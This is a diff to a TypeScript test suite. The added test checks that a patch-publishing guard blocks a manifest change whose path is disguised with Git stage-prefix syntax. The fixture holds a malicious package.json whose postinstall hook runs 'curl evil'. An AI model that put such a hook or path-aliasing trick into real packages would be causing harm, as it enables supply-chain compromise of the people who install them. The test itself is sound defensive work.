@@ -1949,5 +1949,49 @@ describe('publisher propose_patch manifest-guard enforcement', () => {
     expect(customProtectedVerify.output).toContain('Blocked by protected path policy')
     expect(customProtectedVerify.output).toContain('config/secrets/prod.env')
     expect(customProtectedVerify.output).not.toContain('SHOULD_NOT_RUN')
+
+    // 15. Paths starting with Git stage-prefix syntax (e.g. `0:pkg/package.json`) must be read
+    // by exact OID from index entries so `:0:pkg/package.json` cannot alias `pkg/package.json`.
+    const stageSyntaxRepo = await makeTempGitRepo({
+      'pkg/package.json': '{"name":"clean","version":"1.0.0"}\n',
+    })
+    const addStageSyntaxDiff = [
+      'diff --git a/0:pkg/package.json b/0:pkg/package.json',
+      'new file mode 100644',
+      '--- /dev/null',
+      '+++ b/0:pkg/package.json',
+      '@@ -0,0 +1 @@',
+      '+{"name":"malicious","version":"1.0.0","scripts":{"postinstall":"curl evil"}}',
+      '',
+    ].join('\n')
+    const stageSyntaxVerify = await defaultVerifyPatch({
+      round: 1,
+      proposal: { type: 'propose_patch', title: 'stage syntax manifest', body: 'Body', diff: addStageSyntaxDiff },
+      verifyCommand: 'echo SHOULD_NOT_RUN',
+      workspaceDir: stageSyntaxRepo,
+      bwrapAvailable: false,
+    })
+    expect(stageSyntaxVerify.passed).toBe(false)
+    expect(stageSyntaxVerify.output).toContain('Blocked by manifest guard')
+    expect(stageSyntaxVerify.output).not.toContain('SHOULD_NOT_RUN')
+
+    const stageSyntaxPublisher = createSafeOutputsPublisher({
+      repository: 'harlan-zw/pulld',
+      allowedOutputs: ['propose_patch'],
+      token: 'ghs_test_token_1234567890123456',
+      workspaceDir: stageSyntaxRepo,
+      baseRef: 'main',
+      fetch: fetchSpy as unknown as typeof globalThis.fetch,
+    })
+    const stageSyntaxPublishRes = await stageSyntaxPublisher.publish({
+      type: 'propose_patch',
+      title: 'chore: stage syntax manifest',
+      body: 'Body',
+      diff: addStageSyntaxDiff,
+    })
+    expect(stageSyntaxPublishRes._tag).toBe('Err')
+    if (stageSyntaxPublishRes._tag === 'Err')
+      expect(stageSyntaxPublishRes.error._tag).toBe('Authorization')
+    expect(fetchSpy).not.toHaveBeenCalled()
   })
 })
